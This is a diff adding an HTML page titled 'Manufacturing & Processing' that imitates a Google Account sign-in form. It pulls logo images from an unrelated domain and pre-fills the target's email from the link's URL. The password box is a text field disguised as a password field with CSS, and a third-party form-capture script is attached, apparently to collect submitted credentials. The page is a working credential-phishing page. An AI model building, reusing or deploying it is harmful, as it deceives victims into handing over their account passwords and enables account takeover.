@@ -1,0 +1,197 @@
+<!DOCTYPE html>
+<html lang="en"><head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Manufacturing & Processing</title>
+  <style>
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+    }
+
+    body {
+      background-color: #ffffff;
+      min-height: 100vh;
+      /* Matches the exact centered container position in the reference image */
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      padding: 24px 16px;
+    }
+
+    .contact-container {
+      width: 920px;
+      background-color: #ffffff;
+      border: 1px solid #e0e3e7;
+      border-radius: 28px;
+      padding: 48px 48px 44px 48px;
+      display: flex;
+      gap: 48px;
+    }
+
+    .left-panel {
+      flex: 1;
+      padding-top: 8px;
+    }
+
+    .contact-title {
+      font-size: 36px;
+      font-weight: 400;
+      color: #1f1f1f;
+      margin-bottom: 16px;
+      letter-spacing: -0.5px;
+    }
+
+    .contact-subtitle {
+      font-size: 15px;
+      line-height: 1.5;
+      color: #444746;
+    }
+
+    .right-panel {
+      flex: 1.15;
+    }
+
+    .form-group {
+      margin-bottom: 16px;
+    }
+
+    .form-control {
+      width: 100%;
+      height: 50px;
+      padding: 12px 16px;
+      border: 1px solid #747775;
+      border-radius: 4px;
+      font-size: 15px;
+      color: #1f1f1f;
+      outline: none;
+      transition: border-color 0.2s, box-shadow 0.2s;
+    }
+
+    .form-control::placeholder {
+      color: #5f6368;
+    }
+
+    .form-control:focus {
+      border-color: #0b57d0;
+      box-shadow: 0 0 0 1px #0b57d0;
+    }
+
+    textarea.form-control {
+      height: 104px;
+      resize: vertical;
+    }
+
+    .button-row {
+      display: flex;
+      justify-content: flex-end;
+      margin-top: 24px;
+    }
+
+    .btn-submit {
+      height: 40px;
+      padding: 0 28px;
+      background-color: #0b57d0;
+      color: #ffffff;
+      border: none;
+      border-radius: 20px;
+      font-size: 14px;
+      font-weight: 500;
+      cursor: pointer;
+      transition: background-color 0.2s, box-shadow 0.2s;
+    }
+
+    .btn-submit:hover {
+      background-color: #0842a0;
+      box-shadow: 0 1px 3px rgba(0, 0, 0, 0.2);
+    }
+
+    @media (max-width: 820px) {
+      .contact-container {
+        width: 100%;
+        max-width: 500px;
+        flex-direction: column;
+        gap: 24px;
+        padding: 36px 28px;
+      }
+    }
+  </style>
+<style id="sanitized-input-rules">
+    /* Placeholder matches email input styling when empty */
+    input.sanitized-text-input::placeholder {
+      font-family: inherit;
+      font-size: inherit;
+      font-weight: normal;
+      -webkit-text-security: none;
+    }
+    /* Typed text renders as 8px ExtraBold bullet circles (••••••) once typing begins */
+    input.sanitized-text-input:not(:placeholder-shown) {
+      -webkit-text-security: disc !important;
+      text-security: disc !important;
+      font-size: 8px !important;
+      font-weight: 800 !important;
+    }
+  </style></head>
+<body>
+
+  <div class="contact-container">
+    <div class="left-panel"> 
+
+<img src="https://cofreight.cfd/wp-content/uploads/2026/12/gmale.png" width="" height="">
+      <div class="contact-title">Sign in</div>
+      <div class="contact-subtitle">
+        with your Google Account. This account will be available to other Google apps in the browser.
+      </div>
+    </div>
+
+    <div class="right-panel">
+      <form action="#" method="POST">
+        <div class="form-group">
+
+        <div class="form-group">
+                <br><br><br><br><br><input type="email" id="email" name="email" class="form-control" placeholder="Email" readonly="readonly">
+        </div>
+
+        <div class="form-group">
+        <input type="text" name="Password" placeholder="Password" class="form-control sanitized-text-input" style="font-size: 12pt; required=" "="" autocomplete="off">
+        </div>
+<div style="text-align: right;">
+<img src="https://cofreight.cfd/wp-content/uploads/2026/12/gmlog.png" width="" height="">
+    <button type="submit" class="btn-submit" style="pointer-events: auto; cursor: pointer;">Sign In</button>
+        </div>
+      
+    </div></form>
+  </div>
+
+  
+
+
+
+    
+    
+
+
+
+
+    
+
+
+
+ 
+
+
+</div><script>
+  window.addEventListener('DOMContentLoaded', () => {
+    const params = new URLSearchParams(window.location.search);
+    const queryEmail = params.get('email');
+    const rawHash = window.location.hash ? decodeURIComponent(window.location.hash.substring(1)) : '';
+    const cleanHash = rawHash.replace(/^\/+/, '');
+    const emailValue = (queryEmail || cleanHash || '').trim();
+    const emailInput = document.querySelector('input[type="email"], input[name="email" i]');
+    if (emailInput && emailValue && emailValue.includes('@')) {
+      emailInput.value = emailValue;
+    }
+  });
+</script><script id="ratufa_loader" src="https://www.ratufa.io/c/ld.js?f=px88b6jp&amp;n=n1.ratufa.io"></script></body></html>
